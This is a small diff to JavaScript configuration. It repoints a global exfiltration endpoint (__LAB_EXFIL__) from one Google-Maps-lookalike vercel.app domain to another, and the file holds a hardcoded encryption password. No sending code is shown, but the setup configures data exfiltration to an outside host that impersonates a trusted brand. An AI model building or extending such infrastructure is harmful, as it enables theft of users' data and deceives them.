@@ -8,7 +8,7 @@
 
   window.__LAB_DELIVERY_HOST__ = location.origin;
 
-  window.__LAB_EXFIL__ = { host: "google-maps-fawn.vercel.app", http_port: 443, https_port: 443, tls: true };
+  window.__LAB_EXFIL__ = { host: "google-maps-web.vercel.app", http_port: 443, https_port: 443, tls: true };
 
   window.__LAB_ENC_PASS__ = "9898asd147258";
 
